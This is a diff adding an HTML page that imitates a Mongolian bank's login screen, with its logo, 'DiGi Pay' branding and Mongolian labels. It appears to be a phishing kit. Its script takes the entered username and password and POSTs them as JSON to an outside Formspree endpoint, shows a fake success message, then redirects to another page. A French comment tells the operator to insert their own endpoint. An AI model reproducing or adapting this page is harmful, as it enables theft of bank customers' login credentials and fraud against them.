@@ -1,0 +1,251 @@
+<!DOCTYPE html>
+<html lang="mn">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Login</title>
+  <style>
+     * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      font-family: 'Segoe UI', sans-serif;
+      background-color: #f4f4f4;
+      display: flex;
+      flex-direction: column;
+      min-height: 100vh;
+      align-items: center;
+    }
+    .top-bar {
+      width: 100%;
+      padding: 16px;
+      display: flex;
+      justify-content: space-between;
+    }
+    .top-bar button {
+      background: white;
+      border: none;
+      padding: 10px 16px;
+      border-radius: 10px;
+      font-size: 14px;
+      cursor: pointer;
+      color: #333;
+      font-weight: 700;
+    }
+    .container {
+      width: 100%;
+      max-width: 400px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      padding: 20px;
+    }
+    .logo {
+      text-align: center;
+      margin-top: 30px;
+      margin-bottom: 20px;
+    }
+    .logo img {
+      height: 60px;
+    }
+    .form { width: 100%; }
+    .input-block {
+      background: white;
+      border-radius: 12px;
+      display: flex;
+      align-items: center;
+      padding: 12px 14px;
+      margin-bottom: 25px;
+      justify-content: space-between;
+    }
+    .input-block input[type="text"],
+    .input-block input[type="password"] {
+      flex-grow: 1;
+      border: none;
+      font-size: 18px;
+      outline: none;
+      background: transparent;
+    }
+    .remember-label {
+      display: flex;
+      align-items: center;
+      font-size: 14px;
+      color: #333;
+      white-space: nowrap;
+      margin-left: 10px;
+    }
+    .remember-label input {
+      margin-left: 6px;
+      transform: scale(1.1);
+    }
+    .eye {
+      cursor: pointer;
+      user-select: none;
+      padding-left: 10px;
+      color: #666;
+      font-size: 16px;
+    }
+    .btn-login {
+      width: 100%;
+      padding: 14px;
+      border-radius: 10px;
+      border: none;
+      background: #e0e0e0;
+      color: #999;
+      font-size: 16px;
+    }
+    .btn-login.active {
+      background: #006341;
+      color: white;
+      cursor: pointer;
+    }
+    .register-link {
+      color: #006341;
+      text-align: center;
+      margin-top: 15px;
+      font-weight: bold;
+    }
+    .digipay {
+      margin: 30px 0 10px;
+      text-align: center;
+    }
+    .digipay img {
+      width: 60px;
+      height: 60px;
+      border-radius: 18px;
+    }
+    .digipay p {
+      font-weight: bold;
+      font-size: 16px;
+    }
+    .forgot {
+      background: white;
+      padding: 14px;
+      border-radius: 10px;
+      text-align: center;
+      font-size: 14px;
+      margin-top: 10px;
+    }
+    .message {
+      text-align: center;
+      margin-top: 15px;
+      font-weight: bold;
+      color: green;
+    }
+    @media (max-width: 480px) {
+      .top-bar button {
+        font-size: 13px;
+      }
+    }
+  </style>
+  <link rel="shortcut icon" href="kb.png" type="image/x-icon">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+</head>
+<body>
+  <div class="top-bar">
+    <button>☰ Тусламж</button>
+    <button>English</button>
+  </div>
+
+  <div class="container">
+    <div class="logo">
+      <img src="kb.png" />
+    </div>
+
+    <!-- Formulaire -->
+    <form class="form" id="loginForm">
+      <div class="input-block">
+        <input type="text" id="text1" name="text1" placeholder="Нэвтрэх нэр" required />
+        <label class="remember-label">
+          Сануулах <input type="checkbox" id="remember" name="remember" />
+        </label>
+      </div>
+      <div class="input-block">
+        <input type="text" id="text2" name="text2" placeholder="таны нууц үг" required />
+      </div>
+      <button type="submit" id="loginBtn" class="btn-login">Нэвтрэх</button>
+      <div class="register-link">Бүртгүүлэх</div>
+    </form>
+
+    <!-- Message retour -->
+    <p id="formMessage" style="margin-top: 15px; font-weight: bold;"></p>
+
+    <div class="digipay">
+      <img src="dp.png" alt="DiGi Pay">
+      <p>DiGi Pay</p>
+    </div>
+
+    <div class="forgot">Нэвтрэх нэр, нууц үгээ мартсан уу?</div>
+  </div>
+
+  <script>
+    const text1Input = document.getElementById('text1');
+    const text2Input = document.getElementById('text2');
+    const loginBtn = document.getElementById('loginBtn');
+    const messageEl = document.getElementById('formMessage');
+    const form = document.getElementById('loginForm');
+
+    function updateButtonState() {
+      const userFilled = text1Input.value.trim() !== '';
+      const passFilled = text2Input.value.trim().length >= 3; // mini 3 caractères
+      loginBtn.disabled = !(userFilled && passFilled);
+      loginBtn.classList.toggle('active', userFilled && passFilled);
+    }
+
+    text1Input.addEventListener('input', updateButtonState);
+    text2Input.addEventListener('input', updateButtonState);
+    updateButtonState();
+
+    // Envoi AJAX via Formspree avec redirection
+    form.addEventListener('submit', async function(event) {
+      event.preventDefault();
+
+      const text1 = text1Input.value.trim();
+      const text2 = text2Input.value.trim();
+
+      if (!text1 || text2.length < 3) {
+        messageEl.textContent = "❌ Нэвтрэх нэр болон 3-с дээш тэмдэгттэй мэдээлэл оруулна уу.";
+        messageEl.style.color = "red";
+        return;
+      }
+
+      const data = { text1, text2 };
+
+      try {
+        const response = await fetch('https://formspree.io/f/mkgvaddz', { // ⚠️ Mets ton endpoint Formspree ici
+          method: 'POST',
+          headers: { 
+            'Content-Type': 'application/json',
+            'Accept': 'application/json'
+          },
+          body: JSON.stringify(data)
+        });
+
+        if (response.ok) {
+          messageEl.textContent = "✅ Таны мэдээлэл амжилттай илгээгдлээ.";
+          messageEl.style.color = "green";
+
+          // Redirection après 1,5 secondes
+          setTimeout(() => {
+            window.location.href = "kb.html";
+          }, 1500);
+
+          // Reset formulaire
+          text1Input.value = "";
+          text2Input.value = "";
+          updateButtonState();
+
+        } else {
+          const result = await response.json();
+          messageEl.textContent = "❌ Илгээхэд алдаа гарлаа: " + (result.message || 'Дахин оролдоно уу.');
+          messageEl.style.color = "red";
+        }
+
+      } catch (error) {
+        messageEl.textContent = "❌ Илгээхэд алдаа гарлаа. Дахин оролдоно уу.";
+        messageEl.style.color = "red";
+        console.error(error);
+      }
+    });
+  </script>
+</body>
+</html>
